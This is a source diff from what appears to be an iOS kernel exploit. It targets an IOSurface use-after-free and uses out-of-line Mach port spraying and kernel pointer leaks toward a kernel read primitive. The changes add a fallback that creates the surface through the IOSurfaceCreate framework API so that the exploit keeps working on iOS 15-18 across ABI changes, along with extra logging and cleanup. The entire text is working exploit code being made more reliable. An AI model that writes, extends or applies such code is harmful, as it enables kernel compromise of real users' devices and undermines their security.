@@ -36,6 +36,7 @@ static io_connect_t g_iosurface_connect = 0;
 static uint32_t g_uaf_surface_id = 0;
 static bool g_uaf_ready = false;
 static uint64_t g_kptr_leak = 0;
+static IOSurfaceRef g_framework_surface = NULL;
 
 // OOL spray state
 static mach_port_t g_ool_ports[2048];
@@ -277,8 +278,8 @@ static int iosurface_ool_spray(uint64_t target_addr, int count)
 // ============================================================
 int iosurface_uaf_trigger(void)
 {
-    if (!g_iosurface_connect) {
-        KREAD_LOG("Not initialized");
+    if (!g_iosurface_connect || !g_uaf_surface_id) {
+        KREAD_LOG("Not initialized (connect=%u surface_id=0x%x)", g_iosurface_connect, g_uaf_surface_id);
         return -1;
     }
 
@@ -413,14 +414,33 @@ int iosurface_uaf_init(void)
         return -1;
     }
 
-    // Create surface via fast path (selectors go through g_iosurface_connect)
+    // Try fast path first (raw struct, works on iOS 15-18)
     g_uaf_surface_id = iosurface_create_fast(g_iosurface_connect, 0x4000);
     if (!g_uaf_surface_id) {
-        KREAD_LOG("Fast path failed, retrying with different alloc_size");
+        KREAD_LOG("Fast path failed, retrying with smaller alloc");
         g_uaf_surface_id = iosurface_create_fast(g_iosurface_connect, 0x100);
     }
+
+    // Framework API fallback (CFDictionary serialized to plist — survives ABI changes)
     if (!g_uaf_surface_id) {
-        KREAD_LOG("Failed to create surface");
+        KREAD_LOG("Fast path unavailable, using IOSurfaceCreate framework API");
+        NSDictionary *props = @{
+            @"IOSurfaceAllocSize":  @(0x4000),
+            @"IOSurfaceWidth":      @(64),
+            @"IOSurfaceHeight":     @(64),
+            @"IOSurfaceBytesPerElement": @(4),
+            @"IOSurfaceBytesPerRow": @(256),
+            @"IOSurfacePixelFormat": @(0x42475241), // 'BGRA'
+        };
+        g_framework_surface = IOSurfaceCreate((__bridge CFDictionaryRef)props);
+        if (g_framework_surface) {
+            g_uaf_surface_id = IOSurfaceGetID(g_framework_surface);
+            KREAD_LOG("Framework surface created (id=0x%x)", g_uaf_surface_id);
+        }
+    }
+
+    if (!g_uaf_surface_id) {
+        KREAD_LOG("Failed to create surface via any method");
         return -1;
     }
 
@@ -436,6 +456,10 @@ int iosurface_uaf_init(void)
 void iosurface_uaf_cleanup(void)
 {
     iosurface_ool_spray_release();
+    if (g_framework_surface) {
+        CFRelease(g_framework_surface);
+        g_framework_surface = NULL;
+    }
     iosurface_uaf_close_connect();
     g_uaf_ready = false;
     g_kptr_leak = 0;
